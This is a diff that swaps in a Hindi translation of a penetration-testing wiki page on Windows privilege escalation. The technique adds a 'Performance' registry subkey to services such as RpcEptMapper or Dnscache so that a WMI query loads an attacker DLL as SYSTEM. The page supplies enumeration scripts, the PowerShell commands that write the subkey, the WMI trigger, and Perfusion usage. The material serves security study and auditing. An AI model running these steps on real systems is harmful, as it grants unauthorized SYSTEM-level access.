@@ -1,20 +1,21 @@
-# Service Registry पर AppendData/AddSubdirectory Permission
+# <span class="translation-source-anchor" id="appenddataaddsubdirectory-permission-over-service-registry"></span>Service Registry पर AppendData/AddSubdirectory अनुमति
 
 {{#include ../../banners/hacktricks-training.md}}
 
-**The original post is** [**https://itm4n.github.io/windows-registry-rpceptmapper-eop/**](https://itm4n.github.io/windows-registry-rpceptmapper-eop/)<sup>[[3]](#references)</sup>
+**मूल पोस्ट यहाँ है** [**https://itm4n.github.io/windows-registry-rpceptmapper-eop/**](https://itm4n.github.io/windows-registry-rpceptmapper-eop/)<sup>[[3]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="summary"></span>सारांश
 
-यदि आपके पास किसी service registry key पर केवल **`Create Subkey`** / **`AppendData/AddSubdirectory`** permissions हैं, तो भी यह privesc के लिए एक अच्छा lead है। आमतौर पर आप `ImagePath`, `ServiceDll` या अन्य मौजूदा values को सीधे **overwrite** नहीं कर सकते, लेकिन फिर भी आप इनके अंतर्गत एक **`Performance`** child key बना सकते हैं:
+यदि सेवा की रजिस्ट्री कुंजी पर आपके पास केवल **`Create Subkey`** / **`AppendData/AddSubdirectory`** अनुमति है, तो भी यह विशेषाधिकार-वृद्धि का एक अच्छा सुराग है। आमतौर पर आप `ImagePath`, `ServiceDll` या अन्य मौजूदा मानों को सीधे अधिलेखित **नहीं कर सकते** , लेकिन फिर भी आप इसके अंतर्गत एक **`Performance`** चाइल्ड कुंजी बना सकते हैं:
 
 - **`HKLM\SYSTEM\CurrentControlSet\Services\RpcEptMapper`**
 - **`HKLM\SYSTEM\CurrentControlSet\Services\Dnscache`**
-- कोई भी अन्य **`HKLM\SYSTEM\CurrentControlSet\Services\<service>`** key, जहाँ आपके token के पास **`KEY_CREATE_SUB_KEY`** हो
+- कोई भी अन्य **`HKLM\SYSTEM\CurrentControlSet\Services\<service>`** कुंजी जहाँ आपके टोकन के पास **`KEY_CREATE_SUB_KEY`** अनुमति हो
 
-यह तरकीब इस तथ्य पर आधारित है कि Windows अभी भी legacy **PerfLib V1** registration model को support करता है। यदि किसी service में **`Performance`** subkey है, तो जब कोई performance counter consumer data का अनुरोध करता है, Windows वहाँ से एक DLL load कर सकता है।
+तरकीब यह है कि Windows अब भी पुराने **PerfLib V1** पंजीकरण मॉडल का समर्थन करता है। यदि किसी सेवा में **`Performance`** सबकी है, तो प्रदर्शन काउंटर का उपभोक्ता डेटा माँगने पर Windows वहाँ से DLL लोड कर सकता है।
 
-Microsoft documentation के अनुसार, minimum registration यह है:<sup>[[1]](#references)</sup>
+Microsoft के दस्तावेज़ों के अनुसार, न्यूनतम पंजीकरण यह है:<sup>[[1]](#references)</sup>
+
 ```text
 HKLM\SYSTEM\CurrentControlSet\Services\<service>\Performance
   Library = C:\Path\payload.dll
@@ -22,29 +23,33 @@ HKLM\SYSTEM\CurrentControlSet\Services\<service>\Performance
   Collect = CollectPerfData
   Close   = ClosePerfData
 ```
-इसलिए offensive takeaway है: **किसी service registry finding को केवल इसलिए discard न करें क्योंकि आपको `SetValue` के बजाय सिर्फ `CreateSubKey` मिला है**।<sup>[[3]](#references)</sup>
 
-## यह code execution के लिए पर्याप्त क्यों है
+इसलिए हमले के नज़रिए से अहम बात यह है: **सेवा की रजिस्ट्री में मिली जानकारी को सिर्फ़ इसलिए नज़रअंदाज़ `CreateSubKey` न करें कि आपको `SetValue` के बजाय केवल अनुमति मिली है**।<sup>[[3]](#references)</sup>
 
-इन services पर `Performance` subkey आमतौर पर default रूप से मौजूद **नहीं** होती, इसलिए आपको **`KEY_CREATE_SUB_KEY`** primitive की आवश्यकता होती है। एक बार key मौजूद हो जाए और उसमें `Library`/`Open`/`Collect`/`Close` मौजूद हों, तो कोई भी **performance counter consumer** DLL load को trigger कर सकता है।<sup>[[3]](#references)</sup>
+## <span class="translation-source-anchor" id="why-this-is-enough-for-code-execution"></span>कोड निष्पादन के लिए यह क्यों पर्याप्त है
 
-कुछ महत्वपूर्ण विवरण:
+आमतौर पर इन सेवाओं में `Performance` सबकी डिफ़ॉल्ट रूप से **मौजूद नहीं** होती, इसलिए आपको **`KEY_CREATE_SUB_KEY`** अनुमति चाहिए। कुंजी मौजूद होने और उसमें `Library`/`Open`/`Collect`/`Close` होने पर, कोई भी **प्रदर्शन काउंटर उपभोक्ता** DLL लोड होने की प्रक्रिया शुरू कर सकता है।<sup>[[3]](#references)</sup>
 
-- **`Library`** value किसी **पूर्ण DLL path** की ओर point कर सकती है।
-- DLL को **`OpenPerfData`**, **`CollectPerfData`**, और **`ClosePerfData`** export करने होंगे और `ERROR_SUCCESS` return करना होगा।
-- Code **consumer के context** में चलता है, **जरूरी नहीं कि vulnerable service process में ही**।
-- Classic `RpcEptMapper` / `Dnscache` case में, एक **WMI performance query** **`wmiprvse.exe`** से DLL को **`NT AUTHORITY\SYSTEM`** के रूप में load करवा सकती है।
+कुछ अहम विवरण:
 
-इसी कारण triage के दौरान यह primitive आसानी से छूट जाती है: parent service key "पूरी तरह writable" नहीं होती, लेकिन फिर भी इसका weaponization किया जा सकता है।
+- **`Library`** मान किसी **DLL के पूर्ण पथ** की ओर संकेत कर सकता है।
+- DLL को **`OpenPerfData`**, **`CollectPerfData`** और **`ClosePerfData`** निर्यात करने चाहिए और `ERROR_SUCCESS` लौटाना चाहिए।
+- कोड **उपभोक्ता के संदर्भ में** चलता है, **ज़रूरी नहीं कि स्वयं असुरक्षित सेवा प्रक्रिया में**।
+- पारंपरिक `RpcEptMapper` / `Dnscache` मामले में, **WMI प्रदर्शन क्वेरी** के कारण **`wmiprvse.exe`** DLL को **`NT AUTHORITY\SYSTEM`** के रूप में लोड कर सकता है।
 
-## Quick enumeration
+इसीलिए जाँच के दौरान इस अनुमति को आसानी से नज़रअंदाज़ किया जा सकता है: मूल सेवा कुंजी पर "पूरी तरह लिखने योग्य" अनुमति नहीं है, फिर भी इसका दुरुपयोग किया जा सकता है।
 
-**AccessChk** के साथ manual spot-check:
+## <span class="translation-source-anchor" id="quick-enumeration"></span>त्वरित गणना
+
+**AccessChk** से मैन्युअल जाँच:
+
 ```bash
 accesschk.exe -k -w hklm\system\currentcontrolset\services\rpceptmapper
 accesschk.exe -k -w hklm\system\currentcontrolset\services\dnscache
 ```
-service keys पर **`CreateSubKey`** वाले low-privileged principals को खोजने का PowerShell example:
+
+सेवा कुंजियों पर **`CreateSubKey`** अनुमति वाले कम विशेषाधिकार प्राप्त प्रिंसिपल खोजने के लिए PowerShell उदाहरण:
+
 ```powershell
 Get-ChildItem HKLM:\SYSTEM\CurrentControlSet\Services | ForEach-Object {
   $weak = (Get-Acl $_.PSPath).Access | Where-Object {
@@ -57,15 +62,17 @@ Get-ChildItem HKLM:\SYSTEM\CurrentControlSet\Services | ForEach-Object {
   }
 }
 ```
-उपयोगी tooling:
 
-- **PrivescCheck**: `Get-ModifiableRegistryPath` विशेष रूप से इस प्रकार की समस्या पहचानने के लिए बनाया गया था।<sup>[[3]](#references)</sup>
+उपयोगी टूल:
+
+- **PrivescCheck**: इस प्रकार की समस्या खोजने के लिए विशेष रूप से `Get-ModifiableRegistryPath` बनाया गया था।<sup>[[3]](#references)</sup>
 - **SharpUp**: `SharpUp.exe audit ModifiableServiceRegistryKeys`
-- **Perfusion**: legacy vulnerable targets पर DLL drop, `Performance` registration, WMI trigger, token duplication और cleanup को automate करता है (उदाहरण के लिए: `Perfusion.exe -c cmd -i -k Dnscache`)।<sup>[[4]](#references)</sup>
+- **परफ्यूज़न**: पुराने संवेदनशील लक्ष्यों पर DLL ड्रॉप, `Performance` पंजीकरण, WMI ट्रिगर, टोकन डुप्लिकेशन और सफ़ाई को स्वचालित करता है (उदाहरण के लिए: `Perfusion.exe -c cmd -i -k Dnscache`)।<sup>[[4]](#references)</sup>
 
-## Abuse flow
+## <span class="translation-source-anchor" id="abuse-flow"></span>दुरुपयोग की प्रक्रिया
 
-`Performance` subkey बनाएं और आवश्यक values भरें:<sup>[[3]](#references)</sup>
+`Performance` सबकी बनाएँ और आवश्यक मान भरें:<sup>[[3]](#references)</sup>
+
 ```powershell
 $svc = 'RpcEptMapper' # or Dnscache / NetBT / another vulnerable service
 $k = "HKLM:\SYSTEM\CurrentControlSet\Services\$svc\Performance"
@@ -75,35 +82,38 @@ New-ItemProperty $k -Name Open -Value 'OpenPerfData' -PropertyType String -Force
 New-ItemProperty $k -Name Collect -Value 'CollectPerfData' -PropertyType String -Force | Out-Null
 New-ItemProperty $k -Name Close -Value 'ClosePerfData' -PropertyType String -Force | Out-Null
 ```
-इसके बाद एक **privileged** performance consumer को trigger करें। `Win32_Perf*` classes पर WMI query इसका एक classic example है:<sup>[[3]](#references)</sup>
+
+इसके बाद **विशेषाधिकार-युक्त** परफ़ॉर्मेंस कंज़्यूमर ट्रिगर करें। इसका एक पारंपरिक उदाहरण `Win32_Perf*` क्लास पर WMI क्वेरी है:<sup>[[3]](#references)</sup>
+
 ```powershell
 powershell.exe -NoProfile -Command "Get-WmiObject -List | Where-Object { $_.Name -like 'Win32_Perf*' } | Out-Null"
 ```
-ऑपरेशनल नोट्स:
 
-- **`perfmon.exe`** लॉन्च करना यह सत्यापित करने के लिए उपयोगी है कि counter registration सही है, लेकिन इससे आमतौर पर DLL केवल **आपके अपने user context** में load होती है।
-- वास्तविक LPE के लिए **privileged** consumer, जैसे **WMI**, को trigger करें।
-- यदि आप अपना exploit लिख रहे हैं, तो DLL के अंदर से सीधे `cmd.exe` spawn करने पर आमतौर पर आपको **session 0** में shell मिलता है। `Perfusion` privileged token को attacker के session में suspended अवस्था में बनाए गए process में duplicate करके इस समस्या को हल करता है।<sup>[[4]](#references)</sup>
-- DLL architecture को target consumer से match करें (**x64 on x64 systems**)।
+संचालन संबंधी टिप्पणियाँ:
 
-## Version notes / हाल के developments
+- **`perfmon.exe`** चलाना यह जाँचने के लिए उपयोगी है कि काउंटर पंजीकरण सही है, लेकिन आमतौर पर इससे DLL केवल **आपके अपने उपयोगकर्ता संदर्भ** में लोड होती है।
+- वास्तविक LPE के लिए, **WMI** जैसे **विशेषाधिकार-युक्त** कंज़्यूमर को ट्रिगर करें।
+- यदि आप अपना एक्सप्लॉइट लिख रहे हैं, तो DLL के भीतर से सीधे `cmd.exe` शुरू करने पर आमतौर पर आपको **सेशन 0** में शेल मिलता है। `Perfusion` हमलावर के सेशन में निलंबित अवस्था में बनाई गई प्रक्रिया में विशेषाधिकार-युक्त टोकन की डुप्लिकेट बनाकर इस समस्या का समाधान करता है।<sup>[[4]](#references)</sup>
+- DLL का आर्किटेक्चर लक्ष्य कंज़्यूमर के आर्किटेक्चर से मेल खाना चाहिए (**x64 सिस्टम पर x64**)।
 
-Historically, built-in weak keys ये थीं:<sup>[[4]](#references)</sup>
+## <span class="translation-source-anchor" id="version-notes--recent-developments"></span>संस्करण संबंधी टिप्पणियाँ / हाल के घटनाक्रम
+
+ऐतिहासिक रूप से, पहले से मौजूद कमज़ोर कुंजियाँ थीं:<sup>[[4]](#references)</sup>
 
 - **Windows 7 / Windows Server 2008 R2**: `RpcEptMapper` और `Dnscache`
-- **Windows 8 / Windows Server 2012**: `RpcEptMapper`
+- **विंडोज़ 8 / विंडोज़ सर्वर 2012**: `RpcEptMapper`
 
-`Perfusion` के अनुसार, **April 2021** updates ने updated **Windows 8 / Windows Server 2012** पर आसान exploitation path हटा दिया, जबकि **Windows 7 / Windows Server 2008 R2** में **`Dnscache`** के माध्यम से exploitation संभव रहा।<sup>[[4]](#references)</sup>
+`Perfusion` के अनुसार, **अप्रैल 2021** के अपडेट ने अपडेट किए गए **Windows 8 / Windows Server 2012** पर आसान एक्सप्लॉइटेशन का रास्ता बंद कर दिया, जबकि **Windows 7 / Windows Server 2008 R2** पर **`Dnscache`** के ज़रिए अब भी एक्सप्लॉइट किया जा सकता था।<sup>[[4]](#references)</sup>
 
-यह primitive **केवल historical नहीं है**। **January 2025** में Microsoft ने एक संबंधित AD DS issue को patch किया, जिसमें **`Network Configuration Operators`** के members **`Dnscache`** और **`NetBT`** के अंतर्गत subkeys बना सकते थे, और supported systems पर **SYSTEM** तक पहुंचने के लिए उसी **Performance-counter DLL registration** idea का दोबारा उपयोग किया जा सकता था।<sup>[[2]](#references)</sup>
+यह प्रिमिटिव **सिर्फ़ ऐतिहासिक नहीं है**। **जनवरी 2025** में, Microsoft ने AD DS से जुड़ी एक समस्या को पैच किया, जिसमें **`Network Configuration Operators`** समूह के सदस्य **`Dnscache`** और **`NetBT`** के अंतर्गत सबकी बना सकते थे, और समर्थित सिस्टम पर **Performance-counter DLL पंजीकरण** के इसी विचार का फिर से इस्तेमाल करके **SYSTEM** तक पहुँचा जा सकता था।<sup>[[2]](#references)</sup>
 
-इसलिए modern lesson generic है: जब भी किसी low-privileged principal के पास **`HKLM\SYSTEM\CurrentControlSet\Services\<service>`** पर **`CreateSubKey`** हो, तो finding को dismiss करने से पहले जांचें कि क्या **`Performance`** child key पर्याप्त है।
+इसलिए आज की सामान्य सीख यह है: जब भी किसी कम विशेषाधिकार वाले प्रिंसिपल के पास **`CreateSubKey`** की अनुमति हो **`HKLM\SYSTEM\CurrentControlSet\Services\<service>`**, तो निष्कर्ष को ख़ारिज करने से पहले जाँचें कि क्या **`Performance`** चाइल्ड कुंजी पर्याप्त है।
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [Microsoft Learn - Creating the Application's Performance Key](https://learn.microsoft.com/en-us/windows/win32/perfctrs/creating-the-applications-performance-key)
-- [2] [BirkeP - Active Directory Domain Services Elevation of Privilege Vulnerability (CVE-2025-21293)](https://birkep.github.io/posts/Windows-LPE/)
-- [3] [itm4n - Windows RpcEptMapper Service Insecure Registry Permissions EoP](https://itm4n.github.io/windows-registry-rpceptmapper-eop/)
-- [4] [itm4n - Perfusion (exploit for the RpcEptMapper registry key permissions vulnerability)](https://github.com/itm4n/Perfusion)
+- [1] [Microsoft Learn - ऐप्लिकेशन की Performance कुंजी बनाना](https://learn.microsoft.com/en-us/windows/win32/perfctrs/creating-the-applications-performance-key)
+- [2] [BirkeP - Active Directory Domain Services में विशेषाधिकार-वृद्धि की कमज़ोरी (CVE-2025-21293)](https://birkep.github.io/posts/Windows-LPE/)
+- [3] [itm4n - Windows RpcEptMapper सेवा की असुरक्षित रजिस्ट्री अनुमतियों से विशेषाधिकार-वृद्धि](https://itm4n.github.io/windows-registry-rpceptmapper-eop/)
+- [4] [itm4n - Perfusion (RpcEptMapper रजिस्ट्री कुंजी अनुमतियों की कमज़ोरी के लिए एक्सप्लॉइट)](https://github.com/itm4n/Perfusion)
 
 {{#include ../../banners/hacktricks-training.md}}
